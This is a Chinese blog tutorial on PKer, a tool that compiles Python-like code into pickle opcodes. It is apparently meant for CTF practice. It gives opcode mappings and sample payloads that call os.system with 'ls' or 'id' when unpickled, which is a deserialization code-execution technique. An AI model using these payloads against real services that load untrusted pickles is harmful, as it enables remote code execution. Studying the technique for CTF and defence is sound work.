+<p class="wp-block-paragraph">PKer是遍历Python AST的形式来自动化解析pickle opcode的工具</p>
+<p class="wp-block-paragraph">可以实现</p>
+<ul class="wp-block-list">
+<li>变量赋值：存到memo中，保存memo下标和变量名即可</li>
+<li>函数调用</li>
+<li>类型字面量构造</li>
+<li>list和dict成员修改</li>
+<li>对象成员变量修改</li>
+</ul>
+<p class="wp-block-paragraph">解析器原理</p>
+<p class="wp-block-paragraph"><a href="https://xz.aliyun.com/news/6608">通过AST来构造pickle opcode</a></p>
+<h2 class="wp-block-heading">PKer的使用</h2>
+<p class="wp-block-paragraph">pickle最主要就是三个函数<code>GLOBAL()</code>、<code>INST()</code>和<code>OBJ()</code></p>
+<pre class="wp-block-preformatted">GLOBAL('os', 'system')             =&gt;  cos\nsystem\n<br/>INST('os', 'system', 'ls')         =&gt;  (S'ls'\nios\nsystem\n<br/>OBJ(GLOBAL('os', 'system'), 'ls')  =&gt;  (cos\nsystem\nS'ls'\no</pre>
+<p class="wp-block-paragraph">return可以返回一个对象</p>
+<pre class="wp-block-preformatted">return           =&gt;  .<br/>return var       =&gt;  g_\n.<br/>return 1         =&gt;  I1\n.</pre>
+<p class="wp-block-paragraph">也可以这样</p>
+<pre class="wp-block-preformatted">#pker_test.py<br/> <br/>i = 0<br/>s = 'id'<br/>lst = [i]<br/>tpl = (0,)<br/>dct = {tpl: 0}<br/>system = GLOBAL('os', 'system')<br/>system(s)<br/>return</pre>
+<pre class="wp-block-preformatted">#命令行下<br/>$ python3 pker.py &lt; pker_tests.py<br/> <br/>b"I0\np0\n0S'id'\np1\n0(g0\nlp2\n0(I0\ntp3\n0(g3\nI0\ndp4\n0cos\nsystem\np5\n0g5\n(g1\ntR."</pre>
+<pre class="wp-block-preformatted">以下module都可以是包含`.`的子module<br/>调用函数时，注意传入的参数类型要和示例一致<br/>对应的opcode会被生成，但并不与pker代码相互等价<br/>​<br/>GLOBAL<br/>对应opcode：b'c'<br/>获取module下的一个全局对象（没有import的也可以，比如下面的os）：<br/>GLOBAL('os', 'system')<br/>输入：module,instance(callable、module都是instance)  <br/>​<br/>INST<br/>对应opcode：b'i'<br/>建立并入栈一个对象（可以执行一个函数）：<br/>INST('os', 'system', 'ls')  <br/>输入：module,callable,para <br/>​<br/>OBJ<br/>对应opcode：b'o'<br/>建立并入栈一个对象（传入的第一个参数为callable，可以执行一个函数））：<br/>OBJ(GLOBAL('os', 'system'), 'ls') <br/>输入：callable,para<br/>​<br/>xxx(xx,...)<br/>对应opcode：b'R'<br/>使用参数xx调用函数xxx（先将函数入栈，再将参数入栈并调用）<br/>​<br/>li[0]=321<br/>或<br/>globals_dic['local_var']='hello'<br/>对应opcode：b's'<br/>更新列表或字典的某项的值<br/>​<br/>xx.attr=123<br/>对应opcode：b'b'<br/>对xx对象进行属性设置<br/>​<br/>return<br/>对应opcode：b'0'<br/>出栈（作为pickle.loads函数的返回值）：<br/>return xxx # 注意，一次只能返回一个对象或不返回对象（就算用逗号隔开，最后也只返回一个元组）</pre>
+<p class="wp-block-paragraph">对于PKer的详细使用后面会加上，不要太过于依赖PKer可以多试试手搓opcode，用PKer作为辅助练习</p>
+<p class="wp-block-paragraph">例题过段时间再加上，最近一直在忙东西</p>
+
